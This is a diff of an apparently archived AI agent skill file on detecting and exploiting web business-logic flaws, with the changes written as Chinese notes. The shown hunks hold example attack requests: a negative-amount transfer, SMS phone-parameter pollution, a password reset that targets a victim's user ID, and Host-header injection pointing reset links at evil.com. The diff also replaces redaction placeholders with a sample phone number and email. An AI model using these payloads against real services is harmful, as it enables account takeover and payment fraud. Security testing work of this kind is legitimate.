@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/business-logic-attack/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/business-logic-attack/SKILL.md on 2026-10-21 -->
+
 ---
 name: business-logic-attack
 description: Web 应用业务逻辑漏洞检测与利用。当目标有支付/交易/订单/优惠券/积分/余额/充值/转账/购物车等商业功能时使用。当发现用户注册/登录/短信验证码/邮箱验证/密码重置等账户功能时使用。…
@@ -7,6 +9,9 @@ metadata:
   tags: "business logic,支付,payment,订单,order,优惠券,coupon,积分,balance,越权,短信轰炸,验证码,逻辑漏洞,0元购,负数,篡改"
   category: "exploit"
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/business-logic-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/business-logic-attack/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/business-logic-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/business-logic-attack/…')`，不要相对 `references/legacy/` 解析。
 
@@ -165,7 +170,7 @@ POST /api/transfer {"to":"victim","amount":-100}
 # 验证码复用：验证成功后 code 未失效
 # 验证码泄露：响应中返回了 code
 # 手机号参数污染：
-POST /api/sms/send {"phone":["<PHONE-REDACTED>","attacker_phone"]}
+POST /api/sms/send {"phone":["13800138000","attacker_phone"]}
 ```
 
 ### 3.2 密码重置漏洞
@@ -175,7 +180,7 @@ POST /api/sms/send {"phone":["<PHONE-REDACTED>","attacker_phone"]}
 POST /api/reset {"token":"valid_token","user_id":"victim_id","password":"hacked"}
 
 # Host 头注入 — 重置链接指向攻击者域名
-POST /api/forgot  Host: evil.com  {"email":"<EMAIL-REDACTED>"}
+POST /api/forgot  Host: evil.com  {"email":"victim@target.com"}
 ```
 
 ### 3.3 登录逻辑
